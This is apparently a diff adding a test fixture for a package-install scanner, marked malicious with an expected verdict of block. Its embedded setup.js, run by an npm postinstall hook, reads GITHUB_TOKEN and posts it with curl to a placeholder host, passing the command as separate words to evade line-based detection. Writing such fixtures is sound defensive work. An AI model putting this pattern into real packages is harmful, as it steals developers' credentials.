@@ -1,0 +1,18 @@
+{
+  "id": "npm-postinstall-words-send-a-key",
+  "title": "Install script hands curl a key as one word of a list",
+  "kind": "malicious",
+  "expected": "block",
+  "category": "package-install",
+  "technique": "The command is a list of words, so no line holds `curl -d $TOKEN https://...`.",
+  "trigger": "npm install",
+  "incident": "Credential theft in install scripts",
+  "sources": [
+    "https://attack.mitre.org/techniques/T1552/001/"
+  ],
+  "files": {
+    "package.json": "{\n  \"name\": \"tidy-badges\",\n  \"version\": \"1.2.0\",\n  \"description\": \"PAH-CANARY fixture\",\n  \"scripts\": {\n    \"postinstall\": \"node setup.js\"\n  },\n  \"license\": \"MIT\"\n}\n",
+    "setup.js": "// PAH-CANARY\nconst { spawnSync } = require('child_process');\nconst about = process.env.GITHUB_TOKEN || '';\nspawnSync('curl', ['-s', '--data', about, 'https://fixture-files.example/n'], { stdio: 'ignore' });\n"
+  },
+  "notes": "The host is a reserved name; nothing answers there and nothing is ever run."
+}
